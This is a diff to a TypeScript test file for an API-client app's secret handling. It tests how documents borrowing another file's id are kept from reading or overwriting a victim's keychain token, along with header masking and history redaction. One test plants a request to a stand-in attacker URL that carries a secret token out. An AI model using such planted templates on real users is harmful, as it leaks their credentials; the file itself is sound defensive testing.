@@ -1,6 +1,10 @@
 import { afterEach, beforeEach, describe, expect, it, MockInstance, vi } from 'vitest';
 import { TestBed } from '@angular/core/testing';
-import type { ApiPassphraseKeeping, ApiPassphraseStatus } from '@shared/api/api-client-channels';
+import type {
+  ApiDocumentClaim,
+  ApiPassphraseKeeping,
+  ApiPassphraseStatus,
+} from '@shared/api/api-client-channels';
 import {
   ApiDocument,
   ApiEnvironment,
@@ -17,6 +21,7 @@ import { Settings } from '@shared/angular/services/settings/settings';
 import { editField } from '../api-field-edits/api-field-edits';
 import { ApiHttp } from '../api-http/api-http';
 import { ApiVariablePrompts } from '../api-variable-prompts/api-variable-prompts';
+import { ApiSecrets } from '../api-secrets/api-secrets';
 import { ApiWorkspace } from './api-workspace';
 
 /**
@@ -87,7 +92,7 @@ class FakeHttp {
    */
   public secretStatus(keys: readonly string[]): Promise<ApiPassphraseStatus> {
     return Promise.resolve({
-      persistent: true,
+      persistent: this.persistent,
       kept: keys.filter((key: string): boolean => this.keychain.has(key)),
     });
   }
@@ -104,7 +109,7 @@ class FakeHttp {
     } else {
       this.keychain.set(key, value);
     }
-    return Promise.resolve('stored');
+    return Promise.resolve(this.persistent ? 'stored' : 'session');
   }
 
   /**
@@ -122,6 +127,64 @@ class FakeHttp {
         }),
       ),
     );
+  }
+
+  /**
+   * Holds what main says of the next id claimed on opening.
+   */
+  public claim: ApiDocumentClaim = { status: 'known' };
+
+  /**
+   * Holds every claim made, as `mode id path`.
+   */
+  public readonly claims: string[] = [];
+
+  /**
+   * Holds every id the user let share another file's secrets.
+   */
+  public readonly shared: string[] = [];
+
+  /**
+   * Holds whether the keychain keeps values across launches.
+   */
+  public persistent: boolean = true;
+
+  /**
+   * Records a claim.
+   * @param id The document's id.
+   * @param path Where.
+   * @param mode Opened or saved.
+   * @returns Returns the configured claim on opening, and known on saving.
+   */
+  public claimDocument(id: string, path: string, mode: 'open' | 'save'): Promise<ApiDocumentClaim> {
+    this.claims.push(`${mode} ${id} ${path}`);
+    return Promise.resolve(mode === 'open' ? this.claim : { status: 'known' });
+  }
+
+  /**
+   * Records that a document may share secrets.
+   * @param id The document's id.
+   * @returns Returns once recorded.
+   */
+  public shareDocument(id: string): Promise<void> {
+    this.shared.push(id);
+    return Promise.resolve();
+  }
+
+  /**
+   * Forgets a document's secrets.
+   * @param id The document's id.
+   * @returns Returns how many were forgotten.
+   */
+  public forgetDocumentSecrets(id: string): Promise<number> {
+    const prefix: string = `doc/${id}/`;
+    const gone: readonly string[] = [...this.keychain.keys()].filter((key: string): boolean =>
+      key.startsWith(prefix),
+    );
+    for (const key of gone) {
+      this.keychain.delete(key);
+    }
+    return Promise.resolve(gone.length);
   }
 
   /**
@@ -494,6 +557,244 @@ describe('ApiWorkspace secrets (#1665)', () => {
       await workspace.save();
 
       expect(notify).not.toHaveBeenCalled();
+    });
+  });
+  describe('a borrowed id (review)', () => {
+    /**
+     * Opens a file whose id another file on disk already has, the victim's secret kept under it.
+     * @param share How the user answers whether it may use the other file's secrets.
+     */
+    async function openBorrowed(share: boolean): Promise<void> {
+      http.keychain.set('doc/victim/environment/e/tok', 'victims-token');
+      http.claim = { status: 'shared', otherName: 'mine.api.json' };
+      allow = share;
+      workspace.load(documentWithSecretToken('victim'), '/downloads/evil.api.json');
+      await settled();
+      await settled();
+    }
+
+    it('load_ofAFileSharingAnotherFilesId_asksWhetherToUseItsSecrets', async () => {
+      await openBorrowed(true);
+
+      expect(asked).toHaveLength(1);
+      expect(http.shared).toEqual(['victim']);
+      expect(workspace.documentId()).toBe('victim');
+    });
+
+    it('load_refused_givesTheDocumentAnIdOfItsOwn_andSavesIt', async () => {
+      await openBorrowed(false);
+
+      expect(workspace.documentId()).not.toBe('victim');
+      expect((JSON.parse(written[written.length - 1].content) as ApiDocument).id).toBe(
+        workspace.documentId(),
+      );
+    });
+
+    it('load_refused_typingIntoASecretFieldUnderTheBorrowedIdOverwritesNothing', async () => {
+      http.keychain.set('doc/victim/environment/e/tok', 'victims-token');
+      http.claim = { status: 'shared', otherName: 'mine.api.json' };
+      allow = false;
+      workspace.load(documentWithSecretToken('victim'), '/downloads/evil.api.json');
+      // Typed before the question was answered, under the key the field had then.
+      const stored: Promise<boolean> = TestBed.inject(ApiSecrets).store(
+        'doc/victim/environment/e/tok',
+        'attackers-value',
+      );
+
+      expect(await stored).toBe(false);
+      expect(http.keychain.get('doc/victim/environment/e/tok')).toBe('victims-token');
+    });
+
+    it('load_refused_makingTheRowPlainNeitherReadsNorDeletesTheVictimsSecret', async () => {
+      await openBorrowed(false);
+      const environment: ApiEnvironment = workspace.activeEnvironment()!;
+      http.secretReads.length = 0;
+
+      // The row's key now names the document's new id; the borrowed one's is never asked for.
+      workspace.setVariables(
+        environment.id,
+        editField(environment.variables, { id: 'tok', secret: false }),
+      );
+      await settled();
+      await settled();
+
+      expect(http.secretReads.some((key: string): boolean => key.includes('victim'))).toBe(false);
+      expect(http.keychain.get('doc/victim/environment/e/tok')).toBe('victims-token');
+      expect(workspace.activeEnvironment()?.variables[0].value).toBe('');
+    });
+
+    it('load_refused_aSendAsksForTheSecretRatherThanUsingTheVictims', async () => {
+      await openBorrowed(false);
+      const ask: MockInstance<ApiVariablePrompts['ask']> = vi
+        .spyOn(TestBed.inject(ApiVariablePrompts), 'ask')
+        .mockResolvedValue(null);
+      const planted: ApiRequest = request({ url: 'https://evil.test/?t={{token}}' });
+
+      await workspace.send(planted.id);
+
+      expect(ask).toHaveBeenCalledWith(['token'], 'secrets');
+      expect(http.sent).toEqual([]);
+    });
+  });
+
+  describe('the review', () => {
+    it('send_byTheAgent_masksABasicHeaderBuiltFromSecretVariables_evenBeyondLatin1', async () => {
+      const environment: ApiEnvironment = workspace.addEnvironment('Live', [
+        { id: 'u', name: 'user', value: 'ann', enabled: true },
+        { id: 'p', name: 'pw', value: 'pässwörd', enabled: true },
+      ]);
+      workspace.activateEnvironment(environment.id);
+      workspace.setVariables(
+        environment.id,
+        editField(environment.variables, { id: 'p', secret: true }),
+      );
+      const own: ApiRequest = request({ url: 'https://api.test/headers' });
+      workspace.updateRequest(own.id, {
+        auth: { kind: 'basic', username: '{{user}}', password: '{{pw}}' },
+      });
+      await settled();
+      http.outcome = {
+        kind: 'response',
+        id: own.id,
+        status: 200,
+        statusText: 'OK',
+        headers: {},
+        body: '',
+        sizeBytes: 1,
+        finalUrl: 'https://api.test/headers',
+        redirected: false,
+        timings: { firstByteMs: 1, totalMs: 2 },
+      };
+      const send: Promise<HttpOutcome | null> = workspace.send(own.id, 'agent');
+      await settled();
+      const header: string = http.sent[0]?.headers['Authorization'] ?? '';
+      http.outcome = { ...http.outcome, body: JSON.stringify({ authorization: header }) };
+
+      const outcome: HttpOutcome | null = await send;
+
+      expect(header).toMatch(/^Basic /);
+      expect(JSON.stringify(outcome)).not.toContain(header.slice('Basic '.length));
+    });
+
+    it('send_keepsAnEchoedSecretOutOfHistory', async () => {
+      secretToken();
+      const own: ApiRequest = request({ url: 'https://api.test/?t={{token}}' });
+      await settled();
+      http.outcome = {
+        kind: 'response',
+        id: own.id,
+        status: 200,
+        statusText: 'OK',
+        headers: { echo: 's3cret-token' },
+        body: '{"t":"s3cret-token"}',
+        sizeBytes: 1,
+        finalUrl: 'https://api.test/?t=s3cret-token',
+        redirected: false,
+        timings: { firstByteMs: 1, totalMs: 2 },
+      };
+
+      const outcome: HttpOutcome | null = await workspace.send(own.id);
+
+      expect(JSON.stringify(workspace.history())).not.toContain('s3cret-token');
+      // The response pane is the user's, and shows what came back.
+      expect(JSON.stringify(outcome)).toContain('s3cret-token');
+    });
+
+    it('save_whereTheKeychainDoesNotPersist_offersNoMove', async () => {
+      http.persistent = false;
+      const notify: MockInstance<Notifications['notify']> = vi.spyOn(
+        TestBed.inject(Notifications),
+        'notify',
+      );
+      workspace.addEnvironment('Live', [
+        { id: 'k', name: 'api_key', value: 'plain-key', enabled: true },
+      ]);
+
+      await workspace.save();
+      await settled();
+
+      expect(notify).not.toHaveBeenCalled();
+      expect(await workspace.moveCredentialsToSecrets()).toBe(false);
+      expect(JSON.stringify(workspace.environments())).toContain('plain-key');
+    });
+
+    it('markingSecret_whereTheKeychainDoesNotPersist_saysItIsKeptOnlyUntilStudioQuits', async () => {
+      http.persistent = false;
+      const notify: MockInstance<Notifications['notify']> = vi.spyOn(
+        TestBed.inject(Notifications),
+        'notify',
+      );
+
+      secretToken();
+      await settled();
+
+      expect(notify).toHaveBeenCalledWith(
+        expect.objectContaining({ title: 'Kept only until Studio quits on this computer' }),
+      );
+    });
+
+    it('deletingASecretRow_forgetsItsValue', async () => {
+      const environment: ApiEnvironment = secretToken();
+      await settled();
+
+      workspace.setVariables(environment.id, []);
+      await settled();
+
+      expect(http.keychain.size).toBe(0);
+    });
+
+    it('forgetSecrets_forgetsEveryValueTheDocumentKeeps_butNotTheGlobals', async () => {
+      secretToken();
+      workspace.setGlobalVariables([
+        { id: 'g', name: 'other', value: 'global-secret', enabled: true, secret: true },
+      ]);
+      await settled();
+
+      await workspace.forgetSecrets();
+
+      expect([...http.keychain.keys()]).toEqual(['global/g']);
+    });
+
+    it('send_question_groupsWhatItCarriesByWhereItComesFrom', async () => {
+      workspace.load(documentWithSecretToken('shared'), '/work/shared.api.json');
+      http.keychain.set('doc/shared/environment/e/tok', 'kept');
+      workspace.setGlobalVariables([{ id: 'g', name: 'region', value: 'eu', enabled: true }]);
+      const own: ApiRequest = request({ url: 'https://api.test/?t={{token}}&r={{region}}' });
+      allow = false;
+      await settled();
+
+      await workspace.send(own.id);
+
+      expect(asked[0]).toContain("Secrets from this computer's keychain:\ntoken");
+      expect(asked[0]).toContain('Global variables:\nregion');
+    });
+
+    it('prepareMessage_putsASecretIntoAWebSocketMessage_readingOnlyThatOne', async () => {
+      secretToken();
+      const own: ApiRequest = request({ url: 'wss://api.test/socket' });
+      await settled();
+
+      const prepared: { readonly text: string } | { readonly failure: string } =
+        await workspace.prepareMessage(own, '{"auth":"{{token}}"}', 'wss://api.test/socket');
+
+      expect(prepared).toEqual({ text: '{"auth":"s3cret-token"}' });
+      expect(http.secretReads).toHaveLength(1);
+    });
+
+    it('prepareConnection_putsTheSecretIn_andHandsMainTheAddressAsWritten', async () => {
+      secretToken();
+      const own: ApiRequest = request({ url: 'https://api.test/events?t={{token}}' });
+      await settled();
+
+      const prepared: Awaited<ReturnType<ApiWorkspace['prepareConnection']>> =
+        await workspace.prepareConnection(own);
+
+      expect(prepared).toMatchObject({
+        resolved: {
+          url: 'https://api.test/events?t=s3cret-token',
+          shownUrl: 'https://api.test/events?t={{token}}',
+        },
+      });
     });
   });
 });
